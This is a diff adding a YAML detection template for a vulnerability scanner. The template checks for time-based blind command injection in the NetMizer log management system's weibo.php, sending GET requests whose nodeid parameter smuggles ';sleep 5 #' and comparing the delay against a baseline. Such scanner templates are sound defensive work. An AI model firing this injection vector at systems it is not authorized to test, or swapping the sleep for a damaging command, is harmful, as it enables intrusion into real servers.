@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0814
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /data/search/weibo.php?action=file&nodeid=;sleep+0+%23+
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：sleep 替换为 0
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /data/search/weibo.php?action=file&nodeid=;sleep+5+%23+
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：shell sleep 5（仅延时探测）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+  - blind-sqli
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: data语料二批 命令执行/文件读取
+    Description: |-
+      基线时间盲注：命令注入 shell sleep，基线 sleep 0 vs 注入 sleep 5，注入趟耗时 ≥ 基线 + 4000ms 即判定。
+      目标非 Linux、sleep 被过滤或需鉴权时漏报。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 语料条目 NetMizer日志管理系统 weibo.php 命令执行漏洞
+  en:
+    Name: Corpus POC Command Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: shell sleep 0 as baseline vs sleep 5; >= baseline + 4000 ms confirms it.
+      Misses on non-Linux targets, filtered sleep, or authenticated endpoints.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by type after a hit.
+    AffectedProducts: Corpus entry NetMizer日志管理系统 weibo.php 命令执行漏洞
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
